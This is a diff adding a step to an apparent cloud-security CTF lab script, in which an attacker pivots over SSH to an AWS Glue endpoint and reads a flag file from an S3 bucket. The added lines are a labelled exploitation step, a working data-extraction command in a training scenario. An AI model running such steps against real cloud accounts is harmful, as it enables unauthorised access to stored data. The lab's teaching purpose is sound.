@@ -362,6 +362,20 @@ ssh -i ${SSH_KEY_PATH} $SSH_OPTS glue@$ENDPOINT_ADDRESS \
 echo ""
 echo -e "${GREEN}✓ Full bucket access confirmed${NC}\n"
 
+# [EXPLOIT] Step 14: Capture the CTF flag from the target bucket
+echo -e "${YELLOW}Step 14: Capturing CTF flag from S3 bucket${NC}"
+show_attack_cmd "Attacker" "aws s3 cp s3://$BUCKET_NAME/flag.txt -"
+FLAG_VALUE=$(ssh -i ${SSH_KEY_PATH} $SSH_OPTS glue@$ENDPOINT_ADDRESS \
+    "aws s3 cp s3://$BUCKET_NAME/flag.txt -" 2>/dev/null)
+if [ -n "$FLAG_VALUE" ] && [ "$FLAG_VALUE" != "None" ]; then
+    echo -e "${GREEN}✓ Flag captured: ${FLAG_VALUE}${NC}"
+    echo -e "${GREEN}✅ CTF FLAG CAPTURED!${NC}"
+else
+    echo -e "${RED}✗ Failed to read flag from s3://$BUCKET_NAME/flag.txt${NC}"
+    exit 1
+fi
+echo ""
+
 # Summary
 # Restore helpful permissions for manual exploration
 restore_helpful_permissions "$SCRIPT_DIR/scenario.yaml"
